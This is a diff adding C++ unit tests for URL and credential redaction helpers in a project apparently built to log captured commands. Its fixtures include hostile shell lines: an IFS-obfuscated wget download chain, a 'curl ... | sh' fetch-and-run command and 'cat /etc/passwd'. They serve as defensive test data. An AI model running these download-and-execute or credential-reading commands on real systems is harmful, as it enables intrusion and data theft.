@@ -8,7 +8,49 @@
 
 namespace {
 
+using arapuca::util::redact_fields;
+using arapuca::util::redact_url;
+using arapuca::util::redact_urls_in_text;
 using arapuca::util::sanitize;
+using arapuca::util::sensitive_key;
+
+TEST(Redaction, CommonCredentialNamesAreSensitive) {
+    for (const char* name : {"pass",
+                             "pwd",
+                             "pw",
+                             "psw",
+                             "sid",
+                             "sig",
+                             "code",
+                             "X-Amz-Signature",
+                             "X-Amz-Credential",
+                             "jwt",
+                             "PHPSESSID",
+                             "session_id",
+                             "user_pass"}) {
+        EXPECT_TRUE(sensitive_key(name)) << name;
+    }
+    for (const char* name : {"user", "side", "design", "page", "q", "lang"}) {
+        EXPECT_FALSE(sensitive_key(name)) << name;
+    }
+}
+
+TEST(Redaction, QueryFragmentAndNestedUrlsAreRedacted) {
+    EXPECT_EQ("user=admin&pass=[redacted]", redact_fields("user=admin&pass=x"));
+    EXPECT_EQ("http://h/cb#access_token=[redacted]&state=1",
+              redact_url("http://h/cb#access_token=abc&state=1"));
+    EXPECT_EQ("http://h/?r=http://inner/&pwd=[redacted]",
+              redact_url("http://h/?r=http://u:p@inner/&pwd=1"));
+}
+
+TEST(Redaction, EveryUrlInACommandLineIsRedacted) {
+    EXPECT_EQ("cd${IFS}/tmp;wget${IFS}http://h/a;wget${IFS}http://h2/b",
+              redact_urls_in_text("cd${IFS}/tmp;wget${IFS}http://h/a;wget${IFS}http://u:p@h2/b"));
+    EXPECT_EQ("x?y wget http://h/?a=1&token=[redacted]",
+              redact_urls_in_text("x?y wget http://root:pw@h/?a=1&token=s"));
+    EXPECT_EQ("curl -o x http://203.0.113.9|sh",
+              redact_urls_in_text("curl -o x http://root:S3cret@203.0.113.9|sh"));
+}
 
 TEST(Redaction, PlainAsciiPassesThrough) {
     const auto result = sanitize("cat /etc/passwd", 100);
